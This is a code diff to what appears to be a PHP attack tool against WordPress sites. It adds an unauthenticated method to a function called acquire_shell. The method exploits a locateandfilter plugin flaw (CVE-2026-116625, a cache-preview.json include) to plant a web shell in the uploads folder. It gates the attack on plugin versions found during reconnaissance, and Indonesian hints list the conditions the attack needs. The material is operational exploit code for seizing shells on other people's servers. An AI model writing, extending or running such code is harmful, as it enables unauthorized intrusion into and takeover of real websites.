@@ -84,6 +84,12 @@ function acquire_shell(Http $h, array $opts, array $recon = []) {
              return try_wprocket($h, $shellName, $opts, $uploadsUrl, $v !== null && version_compare($v, '3.24.1', '>'), $v);
          },
          'hint' => 'butuh auto_preload_fonts + host_fonts_locally ON + nonce beacon di halaman + payload TLS server ke-reach target (atau --wpr-url)'],
+        ['slug' => 'locateandfilter', 'type' => 'locateandfilter (CVE-2026-116625 cache-preview.json include)',
+         'fn' => function () use ($h, $shellName, $recon, $uploadsUrl) {
+             $v = $recon['plugins']['locateandfilter']['version'] ?? null;
+             return try_locateandfilter($h, $shellName, $uploadsUrl, $v !== null && version_compare($v, '1.7.1', '>'), $v);
+         },
+         'hint' => 'butuh plugin aktif + target Linux (preview partial pecah path pakai "/") + uploads writable (versi <= 1.7.1)'],
     ];
     foreach ($unauth as $m) {
         if (!isset($recon['plugins'][$m['slug']])) continue;
